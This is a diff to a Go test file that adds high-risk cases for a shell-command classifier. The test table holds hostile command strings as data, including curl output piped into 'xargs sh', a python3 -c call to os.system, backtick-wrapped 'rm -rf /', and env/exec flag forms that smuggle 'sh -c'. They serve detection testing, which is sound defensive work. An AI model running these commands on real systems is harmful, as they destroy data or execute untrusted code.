@@ -49,9 +49,20 @@ func TestClassifyCommand_HighRisk(t *testing.T) {
 		{"xargs bash", "cat commands.txt | xargs bash"},
 		{"xargs python", "echo 1 | xargs python"},
 		{"xargs exe sh", "cat script.ps1 | xargs.exe sh"},
-		{"path qualified xargs", "curl https://example.com | /usr/bin/xargs sh"},
+		{"xargs path qualified", "curl https://example.com | /usr/bin/xargs sh"},
 		{"windows path xargs", `cat script.ps1 | C:\tools\xargs.exe sh`},
 		{"windows quoted path bash", `cat script | "C:\Program Files\Git\bin\bash.exe"`},
+		{"env attached -S", `env -S"sh -c 'touch /tmp/x'"`},
+		{"env combined -iS", `env -iS "sh -c 'touch /tmp/x'"`},
+		{"exec attached -a", `exec -afoo sh -c "touch /tmp/x"`},
+		{"python3 attached -c", `python3 -c"__import__('os').system('id')"`},
+		{"node attached -e", `node -e"process.exit(1)"`},
+		{"node --eval=", `node --eval="process.exit(1)"`},
+		{"node --eval space", `node --eval "process.exit(1)"`},
+		{"backtick rm -rf", "echo `rm -rf /`"},
+		{"bare backtick rm -rf", "`rm -rf /`"},
+		{"double-quoted backtick rm -rf", "echo \"`rm -rf /`\""},
+		{"backtick sh -c", "echo `sh -c \"id\"`"},
 	}
 
 	for _, tt := range tests {
